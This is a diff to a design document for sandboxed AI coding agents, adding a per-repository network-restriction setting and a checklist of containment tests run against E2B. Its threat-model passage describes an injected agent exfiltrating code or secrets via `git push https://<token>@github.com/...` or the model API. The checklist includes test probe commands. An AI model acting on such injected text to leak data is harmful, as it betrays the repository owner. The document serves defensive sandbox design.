@@ -413,7 +413,8 @@ How it is built:
   current mode is not `open`, the server replaces the sandbox's E2B configuration (`updateNetwork`) and writes
   the names again, so a changed setting reaches kept sandboxes at their next turn. Open to open changes nothing.
 - The profiles' texts follow the mode (the **sandbox** chip, a setup command's note, what an MCP server can
-  reach in Settings), and `PlatformInfo.hostedEgress` carries it to the web app when it is not `open`.
+  reach in Settings), and `PlatformInfo.hostedEgress` carries it to the web app when it is not `open`. A
+  repository's own setting narrows them for its sessions (below).
 
 #### A repository's network list
 
@@ -429,6 +430,208 @@ whole passes 64, the repository's hosts that do not fit are left out and logged 
 changes of one sandbox's network run one at a time on the server (`E2bProvider.serial`), and the root script
 holds `/run/wlp-network.lock` and stages the names file under a `mktemp` name in `/run`, so a connect and an
 allow at the same moment cannot leave `/etc/hosts` empty or E2B's list and the names file from different calls.
+
+**A repository's setting.** Beside its list, a person can make the hosted sandboxes of the agents they start on a
+repository tighter than the deployment. It only ever narrows (`open` > `restricted` > `none`); unset, or in a row
+from before it, it is "as the deployment" (`RepositoryNetworkSetting` in `server/src/contract/repository.ts`, kept
+in the same `repository_network` row, column `setting`). Like the list it is per person, not per repository: the row
+lives in that person's `user` actor and a session reads its own user's, so it applies to the agents they start on
+the repository, and another person's agents on the same repository are unaffected. GitLab repositories have no
+setting.
+
+| Deployment | Setting (shown as) | What its sandboxes get |
+|---|---|---|
+| `open` | unset | `open`, as before |
+| `open` | `restricted` (Restricted) | `restricted`: the platform's hosts, the default presets (`@npm,@pypi,@github`) and the list |
+| `open` | `listed` (Only this list) | `restricted`: the platform's hosts and the list |
+| `open` | `none` (GitHub and the model only) | the platform's hosts only |
+| `restricted` | unset | as before: the platform's hosts, `WLP_E2B_NETWORK_ALLOW` and the list |
+| `restricted` | `listed` (Only this list) | `restricted`: the platform's hosts and the list, without `WLP_E2B_NETWORK_ALLOW` |
+| `restricted` | `none` (GitHub and the model only) | the platform's hosts only |
+| `none` | any | `none`, as the deployment: nothing to choose, and the settings say so |
+
+"The platform's hosts" are those of the table above: the model API (or the relay's host), the git host, the bucket,
+and an agent's own plan API. **GitHub and the model only** (stored as `none`) keeps the git host because the
+platform's clone, fetch and push run in the microVM. It stops package registries and arbitrary hosts. It does not
+stop a determined leak: commands still reach GitHub and the model API, and although they hold no platform GitHub
+token, an agent talked into it by text it read can push the code, or a secret it can read, to another repository
+with a token that text hands it (`git push https://<token>@github.com/...`), or, with the model relay off, send it
+to the model API under someone else's key. It narrows what installs and scripts can reach; it is not a seal for a
+repository that takes work from untrusted text. Under it a blocked host is named in the timeline as elsewhere, no
+request is filed, **Allow for this repository** is refused, and the sandbox's first such line names the setting as
+the likely cause with a link to it. The settings warn at the control when the repository has a setup command,
+which runs in the same sandbox.
+
+A truly strict option would need git off the microVM: clone, fetch and push through a platform-side relay pinned
+to the session's repositories and holding the credential itself, as the model relay holds the model's
+([model-relay.md](model-relay.md)), so that a sandbox could have no route to GitHub at all. That is a note for later;
+it is not built.
+
+**The resume window.** When E2B resumes a paused sandbox it restores its memory, so the processes it held run
+again from that moment: before the platform can act. Between that moment and the re-apply of the network sit the
+answer probe (at most 10 s), the hardening script (at most 30 s) and `updateNetwork` with the pinned names. Nothing
+freezes the session's processes first: the hardening stops only SSH servers, and the tidy that stops a cut-off
+turn's Windlass runs comes after the re-apply. So for those seconds a process left running at the pause has
+whatever network E2B kept: the setting applied before the pause if E2B keeps a sandbox's configuration (the
+checklist's step 3b), or open if it drops it. That can be wider than the setting saved now, not only stale: a save
+that narrows the setting while the sandbox is paused is not given to E2B then (`applyEgress` changes only a running
+sandbox), so E2B holds the older, wider network until the re-apply after the resume. Freezing the session's processes before the platform's own pauses
+(between turns, and the plan's-hour `refresh`) and thawing them after the re-apply is not built: it needs a safe
+way to tell the agent's processes from the platform's in the guest (the lookup stub, a plan's relay) and a thaw on
+every resume path, and E2B's own timeout pause, which the platform cannot precede, would still leave the window.
+Measured against real E2B (the run below): E2B keeps a sandbox's configuration across a pause, a start from the disk
+and the plan's-hour `refresh` (steps 2, 3b, 4, 5), so where the setting did not change while the sandbox was paused the
+restored processes have the setting it had. Where it was narrowed while paused, they had the older, wider network for
+about 0.8 s after the resume (two rounds of a probe reached a raw IP and the npm registry), and the re-apply landed
+1.1 to 1.6 s after the connect began (step 3). E2B refuses `updateNetwork` on a paused sandbox (it answers that the
+sandbox is not found, and the sandbox stays paused and unchanged: step 8), so a save cannot close that window by
+reaching a paused sandbox early. A re-apply that fails on a resume (a connect, a start
+from the disk, a `refresh`) pauses the sandbox again before the error is returned, as a failed hardening does, so
+nothing of the session's goes on running on the network it had.
+
+**Connections already open.** A tightening does not cut a connection that is already open: `updateNetwork` refuses
+new connections to a host taken off the list (a name still pinned in `/etc/hosts` included), but a download that was
+running from that host kept running at its full rate after the save (step 6). What a command started before the
+save can go on sending until it ends.
+
+**The run against real E2B.** The checks run on an in-memory E2B; these steps were run against real E2B on
+2026-12-01 (results after the list) and are kept to run again after a change to the provider, the template or
+E2B's SDK. Against a real deployment (a short-lived deployment label, one repository of your own with a setup
+command that runs `npm ci`), go through these and write down each answer. **[safety]** marks what decides whether a narrowed sandbox can reach what it must
+not; **[speed]** how quickly and completely a tightening lands; **[usable]** whether the narrow settings still work.
+
+1. **[usable]** Make a hosted agent on the repository with **Only this list** and run one turn. On the sandbox,
+   `curl -sI https://registry.npmjs.org` fails and `git ls-remote` of the repository works; the server logs
+   `e2b.network.changed ... restricted`.
+2. **[speed]** Pause it (let it idle out), then read its configuration from E2B before any connect (its API or
+   dashboard, where it shows it): is the network configuration still the one given? Connect (next turn) and check
+   the log shows `e2b.network.changed` before `e2b.sandbox.tidied`, and note the time from the resume (`e2b.sandbox.resumed`)
+   to `e2b.network.changed`: that is the window above, measured.
+3. **[safety]** The window, on an `open` deployment with the setting unset: start a probe in the sandbox (`nohup sh -c
+   'while true; do date +%s.%N; curl -s -o /dev/null -w "%{http_code}\n" https://registry.npmjs.org; sleep 0.2; done'
+   > /tmp/probe.log 2>&1 &`), let it pause, and only then, while it is paused, save **Only this list**. Resume it with a
+   turn: does the probe log any 200 after the resume and before the re-apply's timestamp in the server's log? Any 200
+   there is the narrowing saved while it was paused not yet holding.
+3b. **[safety]** The same on a `restricted` deployment with **Only this list** applied BEFORE the pause: any success
+   in the probe after the resume means E2B dropped the sandbox's configuration across the pause.
+4. **[speed]** A start from the disk: in a root shell of a running sandbox (E2B's terminal or SDK as root), stop E2B's
+   own daemon so the guest stops answering: `kill -STOP "$(pgrep -x envd)"`. The next connect finds it silent and
+   starts it again from the disk (`e2b.sandbox.restarted` in the log): is the network configuration there before
+   the re-apply, and is it there after?
+5. **[speed]** Let a sandbox run long enough that the plan's-hour `refresh` pauses and resumes it before a turn
+   (`e2b.sandbox.refreshed`): does E2B keep the configuration, and does `e2b.network.changed` come before the turn?
+6. **[speed]** Open a long connection to a host the list allows (`curl -o /dev/null` of a large download), then remove
+   the host and save: does `updateNetwork` cut the established connection, or does it run to its end?
+7. **[speed]** Read the sandbox's timeout from E2B before and after a save that narrows a running, unheld sandbox:
+   does `updateNetwork` change it?
+8. **[speed]** Call `updateNetwork` on a paused sandbox (`Sandbox.updateNetwork(id, …)` from the SDK): does E2B accept
+   it without starting the sandbox? If yes, call it for paused sandboxes on a save and the wider-than-saved case
+   of step 3 goes away.
+9. **[safety]** With a host's name still pinned in `/etc/hosts` but taken off the list: is a connection to it refused?
+10. **[usable]** On an `open` deployment, loosen a narrowed sandbox (clear the setting): does E2B accept clearing the
+    configuration (`updateNetwork` with none), and does the sandbox reach any host after?
+11. **[speed]** Make `updateNetwork` fail on a resume (a deployment key without that permission, or the network cut
+    while it runs): the connect fails, and the sandbox ends paused (E2B shows it paused), not running.
+12. **[usable]** With **GitHub and the model only**: the turn clones, the agent's commit is pushed, `npm ci` in the
+    setup command fails, and the timeline's first blocked-host line names the setting with its link.
+13. **[usable]** With **Restricted** under an `open` deployment, and with **Only this list**: clone and push work, and
+    only the expected registries answer.
+
+Results of the run on 2026-12-01 (PR #139 at 5d0f0631; this head's provider over E2B's SDK, under a deployment label
+of its own, from the existing small template `windlass-platform-sandbox`; commands run as the agent's user through
+the provider, with no model turn):
+
+| Step | Result |
+|---|---|
+| 1 | Pass. Only the model API, GitHub and the listed host are allowed: npm and PyPI refused, the listed host 200, the model API 401, `git ls-remote` works, a raw IP refused. |
+| 2 | E2B's `getInfo` shows a paused sandbox's network configuration, the one given. The re-apply landed 1.1 s after the connect began, before `e2b.sandbox.resumed`. |
+| 3 | The limit holds as described: narrowed while paused, the restored probe reached a raw IP and the npm registry for about 0.8 s (two rounds) before the re-apply refused both. |
+| 3b | Pass. E2B kept the configuration across the pause: nothing reached after the resume. |
+| 4 | Pass. E2B kept the configuration across a start from the disk (E2B's reboot-resume of a sandbox whose daemon was stopped); the provider's next connect gave it again with the names pinned. The provider's own restart path was not driven. |
+| 5 | Pass. The `refresh` paused, resumed and re-applied (`e2b.network.changed`) before the hold returned; E2B kept the configuration. |
+| 6 | An established download kept running at full rate after its host was taken off (see "Connections already open"). |
+| 7 | Pass. `updateNetwork` on a running, unheld sandbox left its timeout (`endAt`) unchanged. |
+| 8 | E2B refuses `updateNetwork` on a paused sandbox ("not found"); it stays paused and unchanged. |
+| 9 | Pass. A host taken off the list, its name still pinned, is refused for a new connection. |
+| 10 | Pass. Clearing the configuration (`updateNetwork` with none) is accepted; the sandbox reaches any host after. |
+| 11 | Pass. With the re-apply's `updateNetwork` failing (the failure injected into the provider's client), the connect failed and E2B showed the sandbox paused. |
+| 12 | Pass for the network: clone works, a push reaches GitHub (refused for want of credentials, not by the network), npm refused, the model API reachable. The timeline line was not checked (no server). |
+| 13 | Pass. Restricted under an `open` deployment: npm and PyPI 200, another host refused, git works. |
+
+Not covered by that run: a whole turn with a model, a push with credentials, the timeline's blocked-host line, and
+templates built from this head (the run used the account's existing small template, built by an older build).
+
+With every resume re-applying the network before anything of the session's runs where the platform orders it,
+steps 2, 4 and 5 no longer decide safety: they tell how much work the re-apply does. Steps 3 and 3b do: processes
+restored from memory run from the moment E2B resumes the sandbox, before the platform can act. Step 9 does: a name
+the platform pinned must not let a connection through once the host is off the list.
+
+How it is applied. One pure function turns the deployment, the setting and the list into what E2B is given
+(`repositoryNetwork` in `network.ts`), for a create, every connect and a change. A session holds its network in
+its state (`server/src/actors/agent-session/network.ts`): a turn's start reads it with the secrets
+(`SealedSecrets.networkSetting`), a connect between turns (publishing, reading files, stopping a setup cut off by
+a restart) reads it again first (`internalSessionNetwork`), and a save tells the session (`internalNetworkChanged`).
+
+Order. Every read takes a ticket when it is asked for, and its answer is kept only if no later-asked read was kept
+first. Newest-wins at E2B rests on two things together: every connect and every change hands the provider a live
+reader of the session's state (`latestNetwork`), which the provider calls when it applies the network, not when it
+was asked for; and the provider applies one change at a time per sandbox (`applyNetwork` in `e2b/sandboxes.ts`). So a
+connect that waited while a tighter setting was saved applies the tighter one.
+
+Every resume gives the sandbox its network again, E2B's list and the pinned names, before anything of the
+session's runs where the platform controls the order: a connect (resume, or a start from the disk) right after the
+hardening and before a cut-off turn's leftovers are tidied; the plan's-hour pause and resume (`refresh`) right
+after its hardening, before the turn; a sandbox made from a snapshot at its create, before its first command. This
+does not depend on E2B keeping a sandbox's configuration across a pause, and it covers the deployment's own mode
+too, which before this relied on that. A connect that states no setting is given what this server last gave the
+sandbox; after a restart, with nothing recorded, it is given the narrowest a repository can have (the platform's
+own hosts), never the deployment's alone. E2B's metadata cannot be changed after a sandbox is made, so the setting
+it was made with is recorded there (`wlp_network_setting`) for the logs only; without this server's own record a
+stating connect always sends E2B what it states, so a loosening after a restart arrives, and a change is reported
+as given only when E2B was given it.
+
+A reader of an actor that slept or was deleted gives nothing (its retry is cancelled too); on a resume that counts
+as a failed re-apply, so the sandbox is paused again. The
+provider keeps the connect's reader on its handle, so its own re-apply in `refresh` gives what the session holds
+then, not its own last record. Right after a sandbox is made, the session reads its network again, and after every
+connect it checks that the sandbox was given the change it holds now (`checkNetworkGiven`, comparing the session's
+change number `networkSeq` with the one the sandbox was last given), giving it the current
+one if not: a save it was never told of (one that landed while its first sandbox was being made) reaches it there.
+The push below only makes a change arrive sooner.
+
+When a setting or a list is saved, each of that person's hosted sessions on the repository that has a sandbox,
+running or kept, or read its network in the last two hours (a turn making its first sandbox), reads it again and
+gives it to the sandbox; the page says what happened (given now; given when a paused one starts
+again; given the next time the agent uses a running one that could not be changed now; for one whose change
+failed, that it could not be changed now and is tried again), the save waits at most four seconds, and a session that failed is told
+again in the background three times. A session without a sandbox reads it at its next turn.
+
+| The sandbox | When a tighter setting reaches it |
+|---|---|
+| a turn holds it | at once: E2B's list and the pinned names (`applyEgress`) |
+| running between turns | at once for new connections, E2B's list alone (`updateNetwork`, no connect, so it is neither started nor extended; a connection already open goes on); the names are pinned again at its next connect |
+| paused | at its next connect, which reads the setting again and applies the newest when it runs |
+| made from a snapshot | it is a new sandbox: made with the setting read at that turn's start, and given the newest at the connect that follows |
+
+Loosening takes the same path. A setting that cannot be read for the session's repository (the answer is for
+another project, or the user actor does not answer) fails closed to **GitHub and the model only** without the list,
+never to the deployment's alone: the git host and the model stay reachable, the log says `network.unread`, the
+session's timeline says the sandbox was narrowed, and the setting is read again in the background (after 2, 8, 30,
+60 and 120 s), which gives the sandbox the true setting as soon as it reads. When those are spent the timeline says
+so once, and the next turn or the next save reads it again. A turn whose read answers without the network counts
+as a read that failed. Where the platform's hosts cannot be
+named (an `open` deployment with an `http` `WLP_GITHUB_URL`) a narrowed or fail-closed sandbox is refused with a
+sentence rather than given a network with no model and no git host. A session without a repository gets the deployment's mode. A cross-repository
+feature's own session gets the tightest of its repositories' settings and, once any of them is set, only the hosts
+every repository allows (a host the deployment gives counts for a repository that does not narrow below it), the
+same combination at a turn's start, on **Allow for this repository** and on every reconnect; with none set, the
+lists are joined as before. A readiness check gets the setting, never the list. An `open` deployment whose git
+host cannot be named (an `http` `WLP_GITHUB_URL`) offers no setting, since each would leave a sandbox no hosts at
+all. The sandbox chip states the session's network on a line of its own, from its creation
+(`SessionSummary.networkSetting`), and the setup note and what an MCP server can reach follow it. It applies to
+hosted sandboxes only: on a person's own machine the runner's `--egress` is the machine owner's choice. Settings
+are capped apart from lists: 500 repositories with a setting and 500 with a list. The factory still places items
+by the deployment's mode.
 
 **Blocked hosts.** Out of `open`, the sandbox's resolver is a lookup stub on `127.0.0.1:53`, written and started by
 the same root script that pins the names (`DNS_STUB` in `network.ts`, run with the template's `python3`, so no
